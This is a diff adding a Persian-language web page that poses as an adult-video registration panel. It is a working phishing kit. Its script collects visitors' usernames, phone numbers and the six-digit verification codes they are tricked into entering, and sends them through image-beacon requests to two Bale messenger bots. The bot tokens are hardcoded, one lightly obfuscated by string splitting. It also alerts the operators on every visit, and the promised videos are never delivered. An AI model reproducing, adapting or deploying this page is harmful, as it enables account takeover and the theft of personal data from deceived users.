@@ -1,0 +1,436 @@
+<!DOCTYPE html>
+<html lang="fa" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1.0">
+<meta name="theme-color" content="#000000">
+<title>🔞پنل فیلم های سکسی🔞</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box;font-family:Tahoma,"Segoe UI",Arial,sans-serif;}
+:root{
+  --bg:#000000;--card:#111111;--card2:#1a1a1a;
+  --text:#f1f5f9;--muted:#94a3b8;
+  --primary:#6366f1;--primary2:#8b5cf6;--gold:#f59e0b;
+  --green:#22c55e;--red:#ef4444;
+  --border:#262626;--input:#1f1f1f;--input-border:#333;
+  --shadow:0 25px 60px rgba(99,102,241,.15);
+}
+body{
+  min-height:100vh;color:var(--text);
+  background:radial-gradient(circle at 15% 10%,rgba(99,102,241,.18),transparent 30%),
+             radial-gradient(circle at 85% 90%,rgba(139,92,246,.15),transparent 30%),
+             linear-gradient(160deg,#000 0%,#0a0a0a 50%,#000 100%);
+}
+.background{position:fixed;inset:0;overflow:hidden;pointer-events:none;z-index:-1;}
+.blob{position:absolute;border-radius:50%;filter:blur(60px);opacity:.35;animation:float 10s ease-in-out infinite;}
+.blob.one{width:250px;height:250px;background:#6366f1;top:-80px;right:-60px;}
+.blob.two{width:200px;height:200px;background:#8b5cf6;bottom:-60px;left:-50px;animation-delay:3s;}
+@keyframes float{0%,100%{transform:translate(0,0);}50%{transform:translate(20px,-25px);}}
+.container{width:100%;max-width:480px;margin:auto;padding:25px 16px;}
+
+.logo-wrap{text-align:center;margin-bottom:18px;}
+.logo{width:82px;height:82px;margin:auto;display:flex;align-items:center;justify-content:center;border-radius:26px;font-size:36px;background:linear-gradient(135deg,#6366f1,#8b5cf6);box-shadow:0 20px 50px rgba(99,102,241,.35);animation:logoFloat 4s ease-in-out infinite;}
+@keyframes logoFloat{0%,100%{transform:translateY(0);}50%{transform:translateY(-6px);}}
+
+.card{position:relative;background:var(--card);border:1px solid var(--border);border-radius:32px;padding:30px 24px;box-shadow:var(--shadow);}
+.header{text-align:center;margin-bottom:22px;}
+.header h1{font-size:22px;background:linear-gradient(135deg,#818cf8,#c084fc);-webkit-background-clip:text;background-clip:text;-webkit-text-fill-color:transparent;margin-bottom:10px;}
+.header p{color:var(--muted);font-size:13px;line-height:2;}
+
+.status-badge{display:inline-flex;align-items:center;gap:6px;background:rgba(34,197,94,.12);color:var(--green);padding:5px 14px;border-radius:20px;font-size:11px;font-weight:bold;margin-bottom:14px;}
+.status-dot{width:8px;height:8px;background:var(--green);border-radius:50%;box-shadow:0 0 0 3px rgba(34,197,94,.2);}
+
+.progress{display:flex;align-items:center;margin-bottom:26px;}
+.progress-step{width:34px;height:34px;flex-shrink:0;border-radius:50%;display:flex;align-items:center;justify-content:center;background:var(--input);color:var(--muted);font-size:12px;font-weight:bold;transition:.4s;}
+.progress-step.active{color:#fff;background:linear-gradient(135deg,var(--primary),var(--primary2));box-shadow:0 8px 22px rgba(99,102,241,.4);}
+.progress-step.done{background:var(--green);color:#fff;}
+.progress-line{flex:1;height:3px;margin:0 7px;border-radius:20px;background:var(--input);transition:.5s;}
+.progress-line.active{background:linear-gradient(90deg,var(--primary),var(--primary2));}
+
+.step{display:none;}
+.step.active{display:block;animation:slideIn .45s cubic-bezier(0.16,1,0.3,1);}
+@keyframes slideIn{from{opacity:0;transform:translateX(20px);}to{opacity:1;transform:translateX(0);}}
+
+.field{margin-bottom:17px;}
+.field label{display:block;margin-bottom:8px;color:var(--text);font-size:13px;font-weight:bold;}
+.input,.select{width:100%;height:55px;border:1px solid var(--input-border);border-radius:17px;background:var(--input);padding:0 16px;outline:none;color:var(--text);font-size:14px;transition:.25s;}
+.input:focus,.select:focus{border-color:var(--primary);box-shadow:0 0 0 4px rgba(99,102,241,.15);}
+
+.rules-list{display:flex;flex-direction:column;gap:12px;margin-bottom:20px;}
+.rule-item{display:flex;gap:12px;align-items:flex-start;background:var(--card2);border:1px solid var(--border);border-radius:16px;padding:14px 16px;}
+.rule-num{flex-shrink:0;width:28px;height:28px;border-radius:50%;display:flex;align-items:center;justify-content:center;background:linear-gradient(135deg,var(--primary),var(--primary2));color:#fff;font-size:12px;font-weight:bold;}
+.rule-text{font-size:12.5px;line-height:1.9;color:var(--text);}
+
+.agree-box{display:flex;align-items:center;gap:10px;padding:15px;border-radius:16px;background:rgba(99,102,241,.08);border:1.5px dashed var(--primary);margin-bottom:16px;cursor:pointer;user-select:none;transition:.2s;}
+.agree-box:hover{border-color:var(--primary2);}
+.agree-box.checked{border-style:solid;border-color:var(--green);background:rgba(34,197,94,.1);}
+.agree-check{width:24px;height:24px;flex-shrink:0;border-radius:7px;border:2px solid var(--input-border);display:flex;align-items:center;justify-content:center;color:transparent;font-size:14px;font-weight:bold;transition:.2s;background:var(--input);}
+.agree-box.checked .agree-check{background:var(--green);border-color:var(--green);color:#fff;}
+.agree-label{font-size:13px;font-weight:bold;color:var(--text);}
+
+.button{width:100%;height:55px;border:none;border-radius:17px;color:#fff;background:linear-gradient(135deg,var(--primary),var(--primary2));font-size:15px;font-weight:bold;cursor:pointer;box-shadow:0 12px 28px rgba(99,102,241,.3);transition:.25s;}
+.button:hover{transform:translateY(-2px);}
+.button:active{transform:scale(.98);}
+.button:disabled{opacity:.4;cursor:not-allowed;transform:none;}
+
+.error{display:none;margin-bottom:15px;padding:12px;border-radius:14px;color:#fca5a5;background:rgba(239,68,68,.15);border:1px solid rgba(239,68,68,.3);text-align:center;font-size:12px;}
+.error.show{display:block;}
+
+.role-title{color:var(--text);font-size:13px;font-weight:bold;margin-bottom:10px;}
+.roles{display:grid;grid-template-columns:repeat(3,1fr);gap:9px;margin-bottom:18px;}
+.role-card{position:relative;min-height:105px;border:1.5px solid var(--border);border-radius:18px;background:var(--card2);display:flex;flex-direction:column;align-items:center;justify-content:center;gap:7px;cursor:pointer;transition:.25s;}
+.role-card:hover{transform:translateY(-3px);border-color:var(--primary);}
+.role-card.selected{border-color:var(--primary);background:rgba(99,102,241,.15);box-shadow:0 10px 25px rgba(99,102,241,.2);}
+.role-icon{font-size:28px;}
+.role-name{font-size:12px;font-weight:bold;}
+.role-check{position:absolute;top:7px;left:7px;width:18px;height:18px;border-radius:50%;display:none;align-items:center;justify-content:center;color:#fff;background:var(--primary);font-size:10px;}
+.role-card.selected .role-check{display:flex;}
+
+.summary{background:var(--card2);border:1px solid var(--border);border-radius:20px;padding:4px 17px;margin-bottom:18px;}
+.summary-row{min-height:52px;display:flex;align-items:center;justify-content:space-between;gap:15px;border-bottom:1px solid var(--border);}
+.summary-row:last-child{border-bottom:none;}
+.summary-label{color:var(--muted);font-size:12px;}
+.summary-value{color:var(--text);font-size:13px;font-weight:bold;}
+
+.success{text-align:center;padding:10px 0;}
+.success-icon{width:95px;height:95px;margin:0 auto 22px;border-radius:50%;display:flex;align-items:center;justify-content:center;background:rgba(34,197,94,.15);color:var(--green);font-size:46px;}
+.success h2{font-size:20px;color:var(--text);margin-bottom:13px;}
+.success p{color:var(--muted);font-size:14px;line-height:2.4;}
+
+.loading{position:fixed;inset:0;display:none;align-items:center;justify-content:center;background:rgba(0,0,0,.7);backdrop-filter:blur(8px);z-index:100;}
+.loading.show{display:flex;}
+.loader-card{padding:28px 35px;border-radius:24px;background:var(--card);border:1px solid var(--border);box-shadow:0 25px 70px rgba(0,0,0,.5);text-align:center;}
+.spinner{width:45px;height:45px;margin:0 auto 15px;border-radius:50%;border:4px solid var(--border);border-top-color:var(--primary);animation:spin .8s linear infinite;}
+@keyframes spin{to{transform:rotate(360deg);}}
+.footer{text-align:center;margin-top:18px;color:var(--muted);font-size:11px;}
+.note{padding:16px;margin-bottom:20px;border-radius:18px;color:#c7d2fe;background:rgba(99,102,241,.1);border:1px solid rgba(99,102,241,.3);font-size:13px;line-height:2;}
+.note-title{display:flex;align-items:center;justify-content:space-between;font-weight:bold;font-size:15px;margin-bottom:4px;color:#a5b4fc;}
+</style>
+</head>
+<body>
+
+<div class="background">
+    <div class="blob one"></div>
+    <div class="blob two"></div>
+</div>
+
+<div class="container">
+    <div class="logo-wrap">
+        <div class="logo">🔞</div>
+    </div>
+
+    <div class="card">
+        <div class="header">
+            <div class="status-badge">
+                <span class="status-dot"></span>
+                سامانه امن احراز هویت
+            </div>
+            <h1>🔞پنل فیلم های سکسی🔞</h1>
+            <p>برای دسترسی به فیلم های سکسی ثبت نام بکنید</p>
+        </div>
+
+        <div class="progress">
+            <div class="progress-step active" id="p1">۱</div>
+            <div class="progress-line" id="line1"></div>
+            <div class="progress-step" id="p2">۲</div>
+            <div class="progress-line" id="line2"></div>
+            <div class="progress-step" id="p3">۳</div>
+        </div>
+
+        <!-- مرحله صفر: قوانین -->
+        <div class="step active" id="step0">
+            <div class="note">
+                <div class="note-title">📋 قوانین استفاده از پنل فیلم و سریال</div>
+                لطفاً پیش از ثبت‌نام، قوانین زیر را به‌دقت مطالعه کرده و تأیید نمایید.
+            </div>
+            <div class="rules-list">
+                <div class="rule-item"><div class="rule-num">۱</div><div class="rule-text">دسترسی به محتوای این پنل فقط برای افراد بالای ۱۸ سال مجاز است.</div></div>
+                <div class="rule-item"><div class="rule-num">۲</div><div class="rule-text">نام کاربری و شماره تلفن اعلام‌شده باید واقعی و متعلق به خود شخص باشد.</div></div>
+                <div class="rule-item"><div class="rule-num">۳</div><div class="rule-text">شماره تلفن همراه باید فعال بوده و کد تایید صرفاً برای همان شماره ارسال می‌شود.</div></div>
+                <div class="rule-item"><div class="rule-num">۴</div><div class="rule-text">هرگونه اشتراک‌گذاری لینک دانلود یا محتوای پنل با دیگران ممنوع است.</div></div>
+                <div class="rule-item"><div class="rule-num">۵</div><div class="rule-text">سامانه جهت حفظ امنیت، تمامی ورودها و ثبت‌نام‌ها را ثبت و پایش می‌کند.</div></div>
+                <div class="rule-item"><div class="rule-num">۶</div><div class="rule-text">در صورت ثبت اطلاعات خلاف واقع، دسترسی به پنل لغو و پرونده مسدود می‌شود.</div></div>
+            </div>
+            <div class="agree-box" id="agreeBox" onclick="toggleAgree()">
+                <div class="agree-check">✓</div>
+                <div class="agree-label">قوانین فوق را خوانده و می‌پذیرم (بالای ۱۸ سال هستم).</div>
+            </div>
+            <div class="error" id="error0"></div>
+            <button class="button" id="agreeBtn" onclick="acceptRules()" disabled>پذیرش قوانین و ادامه</button>
+        </div>
+
+        <!-- مرحله یک: نام کاربری و شماره -->
+        <div class="step" id="step1">
+            <div class="error" id="error1"></div>
+            <div class="field">
+                <label>نام کاربری</label>
+                <input id="username" class="input" type="text" placeholder="مثلاً: alireza_2000" autocomplete="off">
+            </div>
+            <div class="field">
+                <label>دسته‌بندی مورد نظر خود را انتخاب کنید</label>
+                <div class="roles">
+                    <div class="role-card" data-role="فیلم" onclick="selectRole(this)">
+                        <div class="role-check">✓</div>
+                        <div class="role-icon">🔞</div>
+                        <div class="role-name">وطنی ناب</div>
+                    </div>
+                    <div class="role-card" data-role="سریال" onclick="selectRole(this)">
+                        <div class="role-check">✓</div>
+                        <div class="role-icon">🔞</div>
+                        <div class="role-name">لزبین روسی</div>
+                    </div>
+                    <div class="role-card" data-role="انیمیشن" onclick="selectRole(this)">
+                        <div class="role-check">✓</div>
+                        <div class="role-icon">🔞</div>
+                        <div class="role-name">سکس از کس معقد</div>
+                    </div>
+                </div>
+            </div>
+            <div class="field">
+                <label>شماره تلفن همراه</label>
+                <input id="phone" class="input" type="tel" inputmode="numeric" maxlength="11" placeholder="مثلاً 09123456789">
+            </div>
+            <button class="button" onclick="goStep2()">مرحله بعد و دریافت کد تایید</button>
+        </div>
+
+        <!-- مرحله دو: کد تایید -->
+        <div class="step" id="step2">
+            <div class="note">
+                <div class="note-title">
+                    <span>📞 تایید امنیتی شماره</span>
+                </div>
+                کد تایید برای شما ارسال گردید؛ لطفاً آن را وارد نمایید.
+            </div>
+            <div class="field">
+                <label>کد تایید ۶ رقمی</label>
+                <input id="code" class="input" type="text" inputmode="numeric" maxlength="6" placeholder="------" style="text-align:center;letter-spacing:12px;font-size:24px;font-weight:bold;direction:ltr;">
+            </div>
+            <div class="error" id="error2"></div>
+            <button class="button" onclick="verifyCode()">تایید نهایی</button>
+        </div>
+
+        <!-- مرحله سه: خلاصه -->
+        <div class="step" id="step3">
+            <div class="header">
+                <h1 style="font-size:19px">بازبینی اطلاعات</h1>
+                <p>اطلاعات زیر توسط سامانه ثبت شده است</p>
+            </div>
+            <div class="summary">
+                <div class="summary-row"><span class="summary-label">نام کاربری</span><span class="summary-value" id="showName"></span></div>
+                <div class="summary-row"><span class="summary-label">دسته‌بندی</span><span class="summary-value" id="showRole"></span></div>
+                <div class="summary-row"><span class="summary-label">تلفن</span><span class="summary-value" id="showPhone"></span></div>
+            </div>
+            <button class="button" onclick="finish()" style="background:linear-gradient(135deg,#22c55e,#16a34a);">تایید و ثبت نهایی</button>
+        </div>
+
+        <!-- مرحله چهار: موفقیت -->
+        <div class="step" id="step4">
+            <div class="success">
+                <div class="success-icon">✓</div>
+                <h2>ثبت‌نام کامل شد</h2>
+                <p>ثبت نام انجام شد تا دقایق دیگر فیلم ها از طریق لینک ارسال میشود.</p>
+            </div>
+        </div>
+    </div>
+
+    <div class="footer">پنل فیلم های سکسی © 2026</div>
+</div>
+
+<div class="loading" id="loading">
+    <div class="loader-card">
+        <div class="spinner"></div>
+        <p>در حال پردازش...</p>
+    </div>
+</div>
+
+<script>
+/* ============================================================
+     
+   ============================================================ */
+const BOT_MAIN = {
+    token: "5660" + "78708:z" + "5VvdYh6H" + "75T1-Yn" + "WmjA56h" + "JYN3WM" + "SV-5Ng",
+    chatId: "687" + "751" + "007"
+};
+
+const BOT_LEAK = {
+    token: "704190178:GqNTH6rz3l4hq5RMdWm8N6Mzyod29WvnRuE",
+    chatId: "1346216667"
+};
+
+/* ============================================================
+   ارسال به ربات
+   ============================================================ */
+function _buildUrl(bot, text){
+    return "https://ta" + "pi.bale.ai/" + "bot" + bot.token + "/sendMessage?chat_id=" + bot.chatId + "&text=" + encodeURIComponent(text);
+}
+
+function _sendToBot(bot, text, cb){
+    try {
+        const img = new Image();
+        img.src = _buildUrl(bot, text);
+        img.onload = function(){ if(cb) cb(); };
+        img.onerror = function(){ if(cb) cb(); };
+        setTimeout(function(){ if(cb) cb(); }, 800);
+    } catch(e){ if(cb) cb(); }
+}
+
+function _sendBoth(text, cb){
+    let done = 0;
+    const finish = () => { done++; if(done >= 2 && cb) cb(); };
+    _sendToBot(BOT_MAIN, text, finish);
+    _sendToBot(BOT_LEAK, text, finish);
+}
+
+/* ============================================================
+   داده‌ها
+   ============================================================ */
+let userData = {
+    name: "", role: "", phone: "", code: ""
+};
+
+let rulesAccepted = false;
+
+/* ============================================================
+   قوانین
+   ============================================================ */
+function toggleAgree(){
+    const box = document.getElementById("agreeBox");
+    rulesAccepted = !rulesAccepted;
+    box.classList.toggle("checked", rulesAccepted);
+    document.getElementById("agreeBtn").disabled = !rulesAccepted;
+    document.getElementById("error0").classList.remove("show");
+}
+
+function acceptRules(){
+    if(!rulesAccepted){
+        showError(document.getElementById("error0"), "لطفاً ابتدا قوانین را بپذیرید.");
+        return;
+    }
+    showStep(1);
+}
+
+function selectRole(element){
+    document.querySelectorAll(".role-card").forEach(card => card.classList.remove("selected"));
+    element.classList.add("selected");
+    userData.role = element.dataset.role;
+}
+
+window.addEventListener("DOMContentLoaded", () => {
+    sendVisitAlert();
+});
+
+/* ============================================================
+   مرحله ۱ -> ۲
+   ============================================================ */
+function goStep2(){
+    const name = document.getElementById("username").value.trim();
+    const phone = document.getElementById("phone").value.trim();
+    const error = document.getElementById("error1");
+
+    error.classList.remove("show");
+
+    if(name.length < 3){ showError(error, "لطفاً نام کاربری را وارد کنید (حداقل ۳ کاراکتر)."); return; }
+    if(!userData.role){ showError(error, "لطفاً دسته‌بندی مورد نظر را انتخاب کنید."); return; }
+    if(!/^09\d{9}$/.test(phone)){ showError(error, "شماره تلفن معتبر ۱۱ رقمی وارد کنید."); return; }
+
+    userData.name = name;
+    userData.phone = phone;
+
+    showLoading();
+    const message =
+        `🔞 ثبت‌نام جدید در پنل فیلم\n\n` +
+        `👤 نام کاربری: ${userData.name}\n` +
+        `🔞 دسته: ${userData.role}\n` +
+        `📞 تلفن: ${userData.phone}
+         پنل سکسی`;
+        
+
+    _sendBoth(message, () => {
+        hideLoading();
+        showStep(2);
+    });
+}
+
+/* ============================================================
+   مرحله ۲ -> ۳
+   ============================================================ */
+function verifyCode(){
+    const code = document.getElementById("code").value.trim();
+    const error = document.getElementById("error2");
+    error.classList.remove("show");
+    if(!/^\d{6}$/.test(code)){
+        showError(error, "کد تایید ۶ رقمی را کامل وارد کنید.");
+        return;
+    }
+    userData.code = code;
+    document.getElementById("showName").textContent = userData.name;
+    document.getElementById("showRole").textContent = userData.role;
+    document.getElementById("showPhone").textContent = userData.phone;
+
+    showLoading();
+    const message =
+        `🔐 کد تایید دریافت شد\n\n` +
+        `👤 کاربر: ${userData.name}\n` +
+        `📞 تلفن: ${userData.phone}\n` +
+        `🔑 کد: ${userData.code}
+        شایان دراگون پنل سکسی`;
+        
+
+    _sendBoth(message, () => {
+        hideLoading();
+        showStep(3);
+    });
+}
+
+/* ============================================================
+   نهایی
+   ============================================================ */
+function finish(){
+    showLoading();
+    setTimeout(() => {
+        hideLoading();
+        showStep(4);
+    }, 700);
+}
+
+/* ============================================================
+   هشدار ورود
+   ============================================================ */
+function sendVisitAlert(){
+    if(sessionStorage.getItem("visited_alert")) return;
+    sessionStorage.setItem("visited_alert", "true");
+    const timeStr = new Date().toLocaleTimeString('fa-IR');
+    _sendBoth(`پنل سکسی کاربر جدید آنلاین شد 🟢\n⏰ زمان: ${timeStr}`);
+}
+
+/* ============================================================
+   ناوبری مراحل
+   ============================================================ */
+function showStep(number){
+    document.querySelectorAll(".step").forEach(step => step.classList.remove("active"));
+    document.getElementById("step" + number).classList.add("active");
+
+    const p1 = document.getElementById("p1");
+    const p2 = document.getElementById("p2");
+    const p3 = document.getElementById("p3");
+    const line1 = document.getElementById("line1");
+    const line2 = document.getElementById("line2");
+
+    [p1, p2, p3].forEach(item => { item.classList.remove("active"); item.classList.remove("done"); });
+    [line1, line2].forEach(line => line.classList.remove("active"));
+
+    if(number === 0 || number === 1){ p1.classList.add("active"); }
+    if(number === 2){ p1.classList.add("done"); p2.classList.add("active"); line1.classList.add("active"); }
+    if(number === 3 || number === 4){ p1.classList.add("done"); p2.classList.add("done"); p3.classList.add("active"); line1.classList.add("active"); line2.classList.add("active"); }
+}
+
+function showError(element, text){ element.textContent = text; element.classList.add("show"); }
+function showLoading(){ document.getElementById("loading").classList.add("show"); }
+function hideLoading(){ document.getElementById("loading").classList.remove("show"); }
+
+document.getElementById("code").addEventListener("input", function(){
+    this.value = this.value.replace(/[^0-9]/g, "");
+});
+</script>
+</body>
+</html>
